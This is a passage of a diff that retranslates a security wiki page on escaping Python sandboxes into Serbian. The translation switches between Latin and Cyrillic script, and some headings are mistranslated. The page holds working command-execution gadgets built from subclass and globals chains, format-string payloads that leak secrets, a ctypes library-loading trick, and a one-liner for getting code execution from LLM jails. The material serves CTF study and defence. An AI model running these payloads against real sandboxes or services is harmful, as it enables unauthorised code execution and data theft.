'Scrypt', 'WrappedSocket', 'PyOpenSSLContext', 'ZipInfo', 'LZMACompressor', 'LZMADecompressor', '_SharedFile', '_Tellable', 'ZipFile', 'Path', '_Flavour', '_Selector', 'JSONDecoder', 'Response', 'monkeypatch', 'InstallProgress', 'TextProgress', 'BaseDependency', 'Origin', 'Version', 'Package', '_Framer', '_Unframer', '_Pickler', '_Unpickler', 'NullTranslations']
 ```
 
-Ima ih mnogo, a **potreban nam je samo jedan** za izvršavanje komandi:
+Има их много, а **потребан нам је само један** да бисмо извршили команде:
 
 ```python
 [ x.__init__.__globals__ for x in ''.__class__.__base__.__subclasses__() if "wrapper" not in str(x.__init__) and "sys" in x.__init__.__globals__ ][0]["sys"].modules["os"].system("ls")
 ```
 
-Možemo uraditi isto i sa **drugim bibliotekama** za koje znamo da se mogu koristiti za **izvršavanje komandi**:
+То исто можемо да урадимо и са **другим библиотекама** за које знамо да се могу користити за **извршавање команди**:
 
 ```python
 #os
@@ -634,7 +634,7 @@ Možemo uraditi isto i sa **drugim bibliotekama** za koje znamo da se mogu koris
 [ x.__init__.__globals__ for x in ''.__class__.__base__.__subclasses__() if "wrapper" not in str(x.__init__) and "pdb" in x.__init__.__globals__ ][0]["pdb"].os.system("ls")
 ```
 
-Pored toga, mogli bismo čak da pretražimo koji moduli učitavaju zlonamerne biblioteke:
+Штавише, могли бисмо чак да потражимо модуле који учитавају злонамерне библиотеке:
 
 ```python
 bad_libraries_names = ["os", "commands", "subprocess", "pty", "importlib", "imp", "sys", "builtins", "pip", "pdb"]
@@ -655,7 +655,7 @@ pdb:
 """
 ```
 
-Štaviše, ako mislite da bi **druge biblioteke** mogle da **pozivaju funkcije za izvršavanje komandi**, možemo da filtriramo i po nazivima funkcija u mogućim bibliotekama:
+Штавише, ако сматрате да **друге библиотеке** могу да **позивају функције за извршавање команди**, можемо и да **филтрирамо према називима функција** у оквиру могућих библиотека:
 
 ```python
 bad_libraries_names = ["os", "commands", "subprocess", "pty", "importlib", "imp", "sys", "builtins", "pip", "pdb"]
@@ -690,10 +690,10 @@ __builtins__: _ModuleLock, _DummyModuleLock, _ModuleLockManager, ModuleSpec, Fil
 """
 ```
 
-## Rekurzivna pretraga Builtins, Globals...
+## <span class="translation-source-anchor" id="recursive-search-of-builtins-globals"></span>Rekurzivna pretraga ugrađenih objekata i globalnih promenljivih...
 
 > [!WARNING]
-> Ovo je prosto **sjajno**. Ako **tražite objekat kao što su globals, builtins, open ili bilo šta drugo**, samo upotrebite ovu skriptu da **rekurzivno pronađete mesta na kojima se taj objekat može naći.**
+> Ovo je jednostavno **sjajno**. Ako **tražite objekat kao što su globals, builtins, open ili bilo šta drugo** , samo upotrebite ovu skriptu da **rekurzivno pronađete mesta na kojima se taj objekat može pronaći.**
 
 ```python
 import os, sys # Import these to find more gadgets
@@ -811,16 +811,16 @@ if __name__ == "__main__":
     main()
 ```
 
-You can check the output of this script on this page:
+Izlaz ove skripte možete da proverite na ovoj stranici:
 
 
 {{#ref}}
 https://github.com/carlospolop/hacktricks/blob/master/generic-methodologies-and-resources/python/bypass-python-sandboxes/broken-reference/README.md
 {{#endref}}
 
-## Python Format String
+## Python format string
 
-Ako **pošaljete** **string** Python-u koji će biti **formatiran**, možete koristiti `{}` za pristup **internim informacijama Pythona.** Možete, na primer, koristiti prethodne primere za pristup globalnim promenljivama ili ugrađenim funkcijama.<sup>[[14]](#references)</sup>
+Ako **prosledite** Pythonu **string** koji treba da bude **formatiran**, možete da upotrebite `{}` da biste pristupili **internim informacijama Pythona.** Na primer, prethodne primere možete da upotrebite za pristup globalnim promenljivama ili ugrađenim objektima.<sup>[[14]](#references)</sup>
 
 ```python
 # Example from https://www.geeksforgeeks.org/vulnerability-in-str-format-in-python/
@@ -842,18 +842,18 @@ st = "{people_obj.__init__.__globals__[CONFIG][KEY]}"
 get_name_for_avatar(st, people_obj = people)
 ```
 
-Imajte na umu da **atributima** možete da pristupite na uobičajen način, pomoću **tačke**, kao u `people_obj.__init__`, a **elementu dict-a** pomoću **uglaste zagrade**, bez navodnika: `__globals__[CONFIG]`
+Obratite pažnju na to da **atributima možete pristupiti** na uobičajen način, pomoću **tačke** , kao u `people_obj.__init__`, a **elementima rečnika** pomoću **uglaste zagrade** , bez navodnika: `__globals__[CONFIG]`
 
-Takođe, imajte na umu da pomoću `.__dict__` možete da izlistate elemente objekta: `get_name_for_avatar("{people_obj.__init__.__globals__[os].__dict__}", people_obj = people)`
+Imajte na umu i da pomoću `.__dict__` možete da nabrojite elemente objekta `get_name_for_avatar("{people_obj.__init__.__globals__[os].__dict__}", people_obj = people)`
 
-Još jedna zanimljiva karakteristika format stringova jeste mogućnost **izvršavanja** funkcija **`str`**, **`repr`** i **`ascii`** nad navedenim objektom dodavanjem **`!s`**, **`!r`** i **`!a`**, tim redom:
+Još jedna zanimljiva osobina formatiranih stringova jeste mogućnost **izvršavanja** **funkcija** **`str`**, **`repr`** i **`ascii`** nad navedenim objektom dodavanjem **`!s`**, **`!r`**, odnosno **`!a`** :
 
 ```python
 st = "{people_obj.__init__.__globals__[CONFIG][KEY]!a}"
 get_name_for_avatar(st, people_obj = people)
 ```
 
-Štaviše, moguće je **napisati nove formatere** u klasama:
+Pored toga, moguće je **napisati nove formatere** u klasama:
 
 ```python
 class HAL9000(object):
@@ -866,17 +866,17 @@ class HAL9000(object):
 #I'm afraid I can't do that.
 ```
 
-**Više primera** za primere sa **format string** možete pronaći na [**https://pyformat.info/**](https://pyformat.info)
+**Još primera** o **primerima** **formatiranih** [**https://pyformat.info/**](https://pyformat.info) stringova možete pronaći na stranici
 
 > [!CAUTION]
-> Pogledajte i sledeću stranicu za gedžete koji mogu da pro**čitaju osetljive informacije iz internih Python objekata**:
+> Pogledajte i sledeću stranicu za gadžete koji mogu da **pročitaju osetljive informacije iz internih Python objekata**:
 
 
 {{#ref}}
 ../python-internal-read-gadgets.md
 {{#endref}}
 
-### Payloads za otkrivanje osetljivih informacija
+### <span class="translation-source-anchor" id="sensitive-information-disclosure-payloads"></span>Payloadi za otkrivanje osetljivih informacija
 
 ```python
 {whoami.__class__.__dict__}
@@ -894,22 +894,22 @@ x = new_user.User(username='{i.find.__globals__[so].mapperlib.sys.modules[__main
 str(x) # Out: clueless
 ```
 
-### LLM Jails bypass
+### <span class="translation-source-anchor" id="llm-jails-bypass"></span>Zaobilaženje LLM zatvora
 
-Iz [ovog izvora](https://www.cyberark.com/resources/threat-research-blog/anatomy-of-an-llm-rce): `().class.base.subclasses()[108].load_module('os').system('dir')`.<sup>[[12]](#references)</sup>
+Od [ovde](https://www.cyberark.com/resources/threat-research-blog/anatomy-of-an-llm-rce): `().class.base.subclasses()[108].load_module('os').system('dir')`.<sup>[[12]](#references)</sup>
 
-### Od format stringa do RCE-a učitavanjem biblioteka
+### <span class="translation-source-anchor" id="from-format-to-rce-loading-libraries"></span>Od formatiranog stringa do RCE-a učitavanjem biblioteka
 
-Prema [**TypeMonkey chall iz ovog writeupa**](https://corgi.rip/posts/buckeye-writeups/), moguće je učitati proizvoljne biblioteke sa diska zloupotrebom ranjivosti format stringa u Pythonu.<sup>[[13]](#references)</sup>
+Prema [**TypeMonkey izazovu iz ovog opisa rešenja**](https://corgi.rip/posts/buckeye-writeups/), moguće je učitati proizvoljne biblioteke sa diska zloupotrebom ranjivosti formatiranog stringa u Pythonu.<sup>[[13]](#references)</sup>
 
-Podsetimo, svaki put kada se u Pythonu izvrši neka radnja, poziva se neka funkcija. Na primer, `2*3` će izvršiti **`(2).mul(3)`**, a **`{'a':'b'}['a']`** će biti **`{'a':'b'}.__getitem__('a')`**.
+Podsetimo, svaki put kada se u Pythonu izvrši neka radnja, poziva se neka funkcija. Na primer, `2*3` će izvršiti **`(2).mul(3)`** , a **`{'a':'b'}['a']`** će se izvršiti kao **`{'a':'b'}.__getitem__('a')`**.
 
-Još sličnih primera možete pronaći u odeljku [**Python execution without calls**](#python-execution-without-calls).
+Više primera ove vrste možete pronaći u odeljku [**Izvršavanje Pythona bez poziva**](#python-execution-without-calls).
 
-Ranjivost format stringa u Pythonu ne omogućava izvršavanje funkcije (ne dozvoljava upotrebu zagrada), pa nije moguće postići RCE na primer pomoću `'{0.system("/bin/sh")}'.format(os)`.\
-Međutim, moguće je koristiti `[]`. Zato, ako neka uobičajena Python biblioteka ima metodu **`__getitem__`** ili **`__getattr__`** koja izvršava proizvoljan kod, moguće ih je zloupotrebiti za postizanje RCE-a.
+Ranjivost formatiranog stringa u Pythonu ne omogućava izvršavanje funkcija (ne omogućava upotrebu zagrada), pa nije moguće ostvariti RCE kao u primeru `'{0.system("/bin/sh")}'.format(os)`.\
+Međutim, moguće je koristiti `[]`. Zato, ako neka uobičajena Python biblioteka ima metodu **`__getitem__`** ili **`__getattr__`** koja izvršava proizvoljan kod, moguće je zloupotrebiti je za postizanje RCE-a.
 
-U potrazi za takvim gadgetom u Pythonu, autor writeupa predlaže ovaj [**GitHub upit za pretragu**](https://github.com/search?q=repo%3Apython%2Fcpython+%2Fdef+%28__getitem__%7C__getattr__%29%2F+path%3ALib%2F+-path%3ALib%2Ftest%2F&type=code). Pronašao je ovaj [primer](https://github.com/python/cpython/blob/43303e362e3a7e2d96747d881021a14c7f7e3d0b/Lib/ctypes/__init__.py#L463):
+Tražeći takav gadžet u Pythonu, autor opisa rešenja predlaže ovaj [**upit za pretragu na GitHubu**](https://github.com/search?q=repo%3Apython%2Fcpython+%2Fdef+%28__getitem__%7C__getattr__%29%2F+path%3ALib%2F+-path%3ALib%2Ftest%2F&type=code). Tamo je pronašao [ovaj](https://github.com/python/cpython/blob/43303e362e3a7e2d96747d881021a14c7f7e3d0b/Lib/ctypes/__init__.py#L463):
 
 ```python
 class LibraryLoader(object):
@@ -933,22 +933,22 @@ cdll = LibraryLoader(CDLL)
 pydll = LibraryLoader(PyDLL)
 ```
 
-Ovaj gadget omogućava **učitavanje biblioteke sa diska**. Zato je potrebno nekako **upisati ili otpremiti biblioteku koju treba učitati**, pravilno kompajliranu za napadnuti server.
+Овај алат омогућава да **учитате библиотеку са диска**. Зато је потребно некако **уписати или отпремити библиотеку која ће се учитавати** на нападнути сервер, правилно компајлирану.
 
 ```python
 '{i.find.__globals__[so].mapperlib.sys.modules[ctypes].cdll[/path/to/file]}'
 ```
 
-Izazov zapravo zloupotrebljava drugu ranjivost na serveru koja omogućava kreiranje proizvoljnih datoteka na disku servera.
+Овај изазов заправо злоупотребљава другу рањивост на серверу која омогућава креирање произвољних датотека на диску сервера.
 
-## Analiza Python objekata
+## <span class="translation-source-anchor" id="dissecting-python-objects"></span>Анализа Python објеката
 
 > [!TIP]
-> Ako želite detaljno da **naučite** o **Python bytecode-u**, pročitajte ovaj **sjajan** tekst o toj temi: [**https://towardsdatascience.com/understanding-python-bytecode-e7edaae8734d**](https://towardsdatascience.com/understanding-python-bytecode-e7edaae8734d)
+> Ако желите да **научите** нешто више о **Python бајткоду** , прочитајте овај **одличан** чланак о тој теми: [**https://towardsdatascience.com/understanding-python-bytecode-e7edaae8734d**](https://towardsdatascience.com/understanding-python-bytecode-e7edaae8734d)
 
-U nekim CTF-ovima može vam biti dato ime **prilagođene funkcije u kojoj se nalazi flag**, a potrebno je da pregledate **unutrašnjost** **funkcije** kako biste ga izdvojili.
+На неким CTF такмичењима може вам бити дат назив **прилагођене функције у којој се налази заставица** , па ћете морати да прегледате **унутрашњост** **функције** да бисте је извукли.
 
-Ovo je funkcija koju treba pregledati:
+Ово је функција коју треба прегледати:
 
 ```python
 def get_flag(some_input):
@@ -961,7 +961,7 @@ def get_flag(some_input):
         return "Nope"
 ```
 
-#### dir
+#### <span class="translation-source-anchor" id="dir"></span>директоријум
 
 ```python
 dir() #General dir() to find what we have loaded
@@ -970,9 +970,9 @@ dir(get_flag) #Get info tof the function
 ['__call__', '__class__', '__closure__', '__code__', '__defaults__', '__delattr__', '__dict__', '__doc__', '__format__', '__get__', '__getattribute__', '__globals__', '__hash__', '__init__', '__module__', '__name__', '__new__', '__reduce__', '__reduce_ex__', '__repr__', '__setattr__', '__sizeof__', '__str__', '__subclasshook__', 'func_closure', 'func_code', 'func_defaults', 'func_dict', 'func_doc', 'func_globals', 'func_name']
 ```
 
-#### globals
+#### <span class="translation-source-anchor" id="globals"></span>глобалне променљиве
 
-`__globals__` and `func_globals`(Isto) Dobija globalno okruženje. U primeru možete videti neke uvezene module, neke globalne promenljive i njihove definisane vrednosti:
+`__globals__` и `func_globals`(исто) дају глобално окружење. У примеру можете видети неке увезене модуле, неке глобалне променљиве и њихов декларисани садржај:
 
 ```python
 get_flag.func_globals
@@ -983,11 +983,11 @@ get_flag.__globals__
 CustomClassObject.__class__.__init__.__globals__
 ```
 
-[**Pogledajte ovde još mesta za pribavljanje globals**](#globals-and-locals)
+[**Овде погледајте још места за добијање глобалних променљивих**](#globals-and-locals)
 
-### **Pristupanje kodu funkcije**
+### <span class="translation-source-anchor" id="accessing-the-function-code"></span>**Приступање коду функције**
 
-**`__code__`** i `func_code`: Možete **pristupiti** ovom **atributu** funkcije da biste **dobili objekat koda** funkcije.
+**`__code__`** и `func_code`: Можете **приступити** овом **атрибуту** функције да бисте **добили објекат кода** функције.
 
 ```python
 # In our current example
@@ -1003,7 +1003,7 @@ dir(get_flag.__code__)
 ['__class__', '__cmp__', '__delattr__', '__doc__', '__eq__', '__format__', '__ge__', '__getattribute__', '__gt__', '__hash__', '__init__', '__le__', '__lt__', '__ne__', '__new__', '__reduce__', '__reduce_ex__', '__repr__', '__setattr__', '__sizeof__', '__str__', '__subclasshook__', 'co_argcount', 'co_cellvars', 'co_code', 'co_consts', 'co_filename', 'co_firstlineno', 'co_flags', 'co_freevars', 'co_lnotab', 'co_name', 'co_names', 'co_nlocals', 'co_stacksize', 'co_varnames']
 ```
 
-### Dobijanje informacija o kodu
+### <span class="translation-source-anchor" id="getting-code-information"></span>Добијање информација о коду
 
 ```python
 # Another example
@@ -1051,7 +1051,7 @@ get_flag.__code__.co_code
 'd\x01\x00}\x01\x00d\x02\x00}\x02\x00d\x03\x00d\x04\x00g\x02\x00}\x03\x00|\x00\x00|\x02\x00k\x02\x00r(\x00d\x05\x00Sd\x06\x00Sd\x00\x00S'
 ```
 
-### **Disasembliranje funkcije**
+### <span class="translation-source-anchor" id="disassembly-a-function"></span>**Растављање функције**
 
 ```python
 import dis
@@ -1081,7 +1081,7 @@ dis.dis(get_flag)
              47 RETURN_VALUE
 ```
 
-Imajte na umu da **ako ne možete da uvezete `dis` u Python sandbox**, možete da pribavite **bytecode** funkcije (`get_flag.func_code.co_code`) i da ga lokalno disasemblirate. Nećete videti sadržaj promenljivih koje se učitavaju (`LOAD_CONST`), ali ih možete pogoditi na osnovu (`get_flag.func_code.co_consts`), jer `LOAD_CONST` takođe navodi pomeraj promenljive koja se učitava.
+Имајте на уму да **ако не можете да увезете `dis` у Python окружењу за тестирање** , можете да преузмете **бајткод** функције (`get_flag.func_code.co_code`) и да га **раставите** локално. Нећете видети садржај учитаних променљивих (`LOAD_CONST`), али их можете погодити на основу (`get_flag.func_code.co_consts`), јер `LOAD_CONST` такође показује померај променљиве која се учитава.
 
 ```python
 dis.dis('d\x01\x00}\x01\x00d\x02\x00}\x02\x00d\x03\x00d\x04\x00g\x02\x00}\x03\x00|\x00\x00|\x02\x00k\x02\x00r(\x00d\x05\x00Sd\x06\x00Sd\x00\x00S')
@@ -1105,10 +1105,10 @@ dis.dis('d\x01\x00}\x01\x00d\x02\x00}\x02\x00d\x03\x00d\x04\x00g\x02\x00}\x03\x0
          47 RETURN_VALUE
 ```
 
-## Kompajliranje Pythona
+## <span class="translation-source-anchor" id="compiling-python"></span>Компајлирање Python кода
 
-Zamislimo sada da nekako možete **izvući informacije o funkciji koju ne možete da izvršite**, ali **morate** da je **izvršite**.\
-Kao u sledećem primeru, **možete da pristupite objektu koda** te funkcije, ali samo na osnovu disasembliranog koda **ne znate kako da izračunate flag** (_zamislite složeniju funkciju `calc_flag`_).<sup>[[3]](#references)</sup>
+Замислимо сада да некако можете да **извучете информације о функцији коју не можете да извршите** , али да је **морате** **извршити** .\
+Као у следећем примеру, **можете приступити објекту кода** те функције, али само читајући растављени код **не знате како да израчунате заставицу** (_замислите сложенију функцију `calc_flag`_).<sup>[[3]](#references)</sup>
 
 ```python
 def get_flag(some_input):
@@ -1123,9 +1123,9 @@ def get_flag(some_input):
         return "Nope"
 ```
 
-### Kreiranje code objekta
+### <span class="translation-source-anchor" id="creating-the-code-object"></span>Креирање објекта кода
 
-Pre svega, treba da znamo **kako da kreiramo i izvršimo code objekat** da bismo mogli da kreiramo jedan koji će izvršiti našu leakovanu funkciju:
+Пре свега, треба да знамо **како да креирамо и извршимо објекат кода** , како бисмо могли да направимо један који ће извршити функцију чији смо код процурили:
 
 ```python
 code_type = type((lambda: None).__code__)
@@ -1147,7 +1147,7 @@ function_type(code_obj, mydict, None, None, None)("secretcode")
 ```
 
 > [!TIP]
-> U zavisnosti od verzije Pythona, **parametri** za `code_type` mogu biti drugačijeg redosleda. Najbolji način da saznate redosled parametara u verziji Pythona koju koristite jeste da pokrenete:
+> У зависности од верзије Python-а, **параметри** функције `code_type` могу бити у **другачијем редоследу**. Најбољи начин да сазнате редослед параметара у верзији Python-а коју користите јесте да покренете:
 >
 > ```
 > import types
@@ -1155,10 +1155,10 @@ function_type(code_obj, mydict, None, None, None)("secretcode")
 > 'code(argcount, posonlyargcount, kwonlyargcount, nlocals, stacksize,\n      flags, codestring, constants, names, varnames, filename, name,\n      firstlineno, lnotab[, freevars[, cellvars]])\n\nCreate a code object.  Not for the faint of heart.'
 > ```
 
-### Rekreiranje leaked funkcije
+### <span class="translation-source-anchor" id="recreating-a-leaked-function"></span>Поновно креирање процуреле функције
 
 > [!WARNING]
-> U sledećem primeru ćemo sve podatke potrebne za rekreiranje funkcije preuzeti direktno iz objekta koda funkcije. U **stvarnom primeru**, **vrednosti** potrebne za izvršavanje funkcije **`code_type`** su ono što ćete morati da leak-ujete.
+> У следећем примеру узећемо све податке потребне за поновно креирање функције директно из објекта кода те функције. U **stvarnom primeru**, sve **vrednosti** za izvršavanje funkcije **`code_type`** jesu ono što **morate da otkrijete**.
 
 ```python
 fc = get_flag.__code__
@@ -1171,12 +1171,12 @@ function_type(code_obj, mydict, None, None, None)("secretcode")
 #ThisIsTheFlag
 ```
 
-### Zaobilaženje odbrana
+### <span class="translation-source-anchor" id="bypass-defenses"></span>Zaobilaženje odbrana
 
-U prethodnim primerima na početku ove objave možete videti **kako da izvršite bilo koji Python kod koristeći funkciju `compile`**. Ovo je zanimljivo zato što možete **izvršiti cele skripte** sa petljama i svim ostalim u **jednoj liniji** (a isto bismo mogli da uradimo koristeći **`exec`**).\
-U svakom slučaju, ponekad može biti korisno da **napravite** **kompajlirani objekat** na lokalnoj mašini i izvršite ga na **CTF mašini** (na primer, zato što nemamo funkciju `compiled` u CTF-u).
+U prethodnim primerima na početku ovog posta možete videti **kako da izvršite bilo koji Python kod pomoću funkcije `compile`**. Ovo je zanimljivo jer možete **izvršiti čitave skripte** sa petljama i svim ostalim u **jednom redu** (a isto bismo mogli da uradimo pomoću **`exec`**).\
+U svakom slučaju, ponekad može biti korisno da **napravite** **kompilirani objekat** na lokalnoj mašini i izvršite ga na **CTF mašini** (na primer, zato što na CTF-u nemamo funkciju `compiled`).
 
-Na primer, hajde da kompajliramo i ručno izvršimo funkciju koja čita _./poc.py_:
+Na primer, hajde da ručno kompajliramo i izvršimo funkciju koja čita _./poc.py_:
 
 ```python
 #Locally
@@ -1205,7 +1205,7 @@ codeobj = code_type(0, 0, 3, 64, bytecode, consts, names, (), 'noname', '<module
 function_type(codeobj, mydict, None, None, None)()
 ```
 
-Ako ne možete da pristupite funkcijama `eval` ili `exec`, možete da napravite **pravu funkciju**, ali će njen direktan poziv obično neuspešno proći uz poruku: _constructor not accessible in restricted mode_. Zato vam je potrebna **funkcija koja nije u ograničenom okruženju da bi pozvala ovu funkciju.**
+Ako ne možete da pristupite funkcijama `eval` ili `exec`, možete da napravite **odgovarajuću funkciju**, ali njen direktan poziv obično neće uspeti i prikazaće grešku: _konstruktor nije dostupan u ograničenom režimu_. Zato vam je potrebna **funkcija izvan ograničenog okruženja koja će pozvati ovu funkciju.**
 
 ```python
 #Compile a regular print
@@ -1215,23 +1215,23 @@ f = ftype(ctype(1, 1, 1, 67, '|\x00\x00GHd\x00\x00S', (None,), (), ('s',), 'stdi
 f(42)
 ```
 
-## Dekompajliranje kompajliranog Python koda
+## <span class="translation-source-anchor" id="decompiling-compiled-python"></span>Dekompajliranje kompajliranog Pythona
 
-Pomoću alata kao što je [**https://www.decompiler.com/**](https://www.decompiler.com) može se **dekompajlirati** zadati kompajlirani Python kod.
+Pomoću alata kao što je [**https://www.decompiler.com/**](https://www.decompiler.com) moguće je **dekompilirati** dati kompajlirani Python kod.
 
-**Pogledajte ovaj tutorijal**:
+**Pogledajte ovaj vodič**:
 
 
 {{#ref}}
 ../../basic-forensic-methodology/specific-software-file-type-tricks/.pyc.md
 {{#endref}}
 
-## Razno o Pythonu
+## <span class="translation-source-anchor" id="misc-python"></span>Razno o Pythonu
 
-### Assert
+### <span class="translation-source-anchor" id="assert"></span>Provera
 
-Python pokrenut uz optimizacije pomoću parametra `-O` ukloniće assert iskaze i sav kod uslovljen vrednošću promenljive **debug**.\
-Zato se provere poput sledeće:<sup>[[6]](#references)</sup>
+Python izvršen uz optimizacije pomoću parametra `-O` ukloniće assert naredbe i sav kod uslovljen vrednošću promenljive **debug**.\
+Zato će provere poput sledeće:<sup>[[6]](#references)</sup>
 
 ```python
 def check_permission(super_user):
@@ -1242,28 +1242,28 @@ def check_permission(super_user):
         print(f"\nNot a Super User!!!\n")
 ```
 
-biće zaobiđeno
+biti zaobiđene
 
-## <span class="translation-source-anchor" id="references"></span>Литература
+## <span class="translation-source-anchor" id="references"></span>Literatura
 
 - [1] [Pyjail](https://lbarman.ch/blog/pyjail/)
-- [2] [Izlazak iz Python sandboxa - CTF Wiki](https://ctf-wiki.github.io/ctf-wiki/pwn/linux/sandbox/python-sandbox-escape/)
-- [3] [Izlazak iz Python sandboxa (write-up za kvalifikacije NdH 2013)](https://blog.delroth.net/2013/03/escaping-a-python-sandbox-ndh-2013-quals-writeup/)
-- [4] [Izlazak iz Python 'sandboxa'](https://gynvael.coldwind.pl/n/python_sandbox_escape)
+- [2] [Zaobilaženje Python sandboxa - CTF Wiki](https://ctf-wiki.github.io/ctf-wiki/pwn/linux/sandbox/python-sandbox-escape/)
+- [3] [Izlazak iz Python sandboxa (izveštaj o kvalifikacijama za NdH 2013)](https://blog.delroth.net/2013/03/escaping-a-python-sandbox-ndh-2013-quals-writeup/)
+- [4] [Izlazak iz Python „sandboxa“](https://gynvael.coldwind.pl/n/python_sandbox_escape)
 - [5] [Eval je zaista opasan](https://nedbatchelder.com/blog/201206/eval_really_is_dangerous.html)
-- [6] [Kako assertions mogu dovesti do hakovanja](https://infosecwriteups.com/how-assertions-can-get-you-hacked-da22c84fb8f6)
+- [6] [Kako zbog assert provera možete biti hakovani](https://infosecwriteups.com/how-assertions-can-get-you-hacked-da22c84fb8f6)
 - [7] [CVE-2023-33733 (RCE pri evaluaciji izraza u ReportLab rl_safe_eval) – NVD](https://nvd.nist.gov/vuln/detail/cve-2023-33733)
-- [8] [c53elyas/CVE-2023-33733 PoC i write-up](https://github.com/c53elyas/CVE-2023-33733)
-- [9] [0xdf: University (HTB) – Exploiting xhtml2pdf/ReportLab CVE-2023-33733 radi dobijanja RCE](https://0xdf.gitlab.io/2025/08/09/htb-university.html)
-- [10] [0xdf: HTB Interpreter – Mirth Connect XStream RCE, probijanje Mirth hash-a i eskalacija privilegija putem Flask f-string eval](https://0xdf.gitlab.io/2026/05/30/htb-interpreter.html)
-- [11] [SECCON CTF 2022 Quals: Autorski write-upovi (na engleskom)](https://blog.arkark.dev/2022/11/18/seccon-en/#misc-latexipy)
-- [12] [Anatomija LLM RCE-a - CyberArk Threat Research Blog](https://www.cyberark.com/resources/threat-research-blog/anatomy-of-an-llm-rce)
-- [13] [Autorski write-upovi za BuckeyeCTF 2024](https://corgi.rip/posts/buckeye-writeups/)
-- [14] [GeeksforGeeks – Ranljivost u str.format() u Pythonu](https://www.geeksforgeeks.org/vulnerability-in-str-format-in-python/)
-- [15] [ur4ndom – GCTF 2022 Treebox](https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/)
-- [16] [checkoway.net - Razmišljanja - Pickle](https://checkoway.net/musings/pickle)
-- [17] [Probijanje AWS MCP Python sandboxa](https://xplo1t-sec.github.io/posts/breaking-the-aws-mcp-python-sandbox/)
-- [18] [PEP 634 - Uparivanje strukturnih obrazaca: Specifikacija](https://peps.python.org/pep-0634/#class-patterns)
-- [19] [Python dokumentacija - Ugrađene funkcije: `eval()` i `str()`](https://docs.python.org/3/library/functions.html)
+- [8] [c53elyas/CVE-2023-33733 PoC i opis](https://github.com/c53elyas/CVE-2023-33733)
+- [9] [0xdf: University (HTB) – iskorišćavanje ranjivosti xhtml2pdf/ReportLab CVE-2023-33733 za dobijanje RCE-a](https://0xdf.gitlab.io/2025/08/09/htb-university.html)
+- [10] [0xdf: HTB Interpreter – Mirth Connect XStream RCE, razbijanje Mirth heševa i eskalacija privilegija putem evaluacije Flask f-string izraza](https://0xdf.gitlab.io/2026/05/30/htb-interpreter.html)
+- [11] [SECCON CTF 2022 квалификации: ауторски водичи (енглески)](https://blog.arkark.dev/2022/11/18/seccon-en/#misc-latexipy)
+- [12] [Анатомија RCE-а у LLM-у — блог о истраживању претњи компаније CyberArk](https://www.cyberark.com/resources/threat-research-blog/anatomy-of-an-llm-rce)
+- [13] [Ауторски водичи за BuckeyeCTF 2024](https://corgi.rip/posts/buckeye-writeups/)
+- [14] [GeeksforGeeks – Рањивост у функцији str.format() у Пајтону](https://www.geeksforgeeks.org/vulnerability-in-str-format-in-python/)
+- [15] [ur4ndom – GCTF 2022 Drvena kutija](https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/)
+- [16] [checkoway.net - Размишљања - Pickle](https://checkoway.net/musings/pickle)
+- [17] [Пробијање AWS MCP Пајтонског окружења за извршавање кода](https://xplo1t-sec.github.io/posts/breaking-the-aws-mcp-python-sandbox/)
+- [18] [PEP 634 - Структурно упаривање шаблона: спецификација](https://peps.python.org/pep-0634/#class-patterns)
+- [19] [Документација за Пајтон - Уграђене функције: `eval()` и `str()`](https://docs.python.org/3/library/functions.html)
 
 {{#include ../../../banners/hacktricks-training.md}}
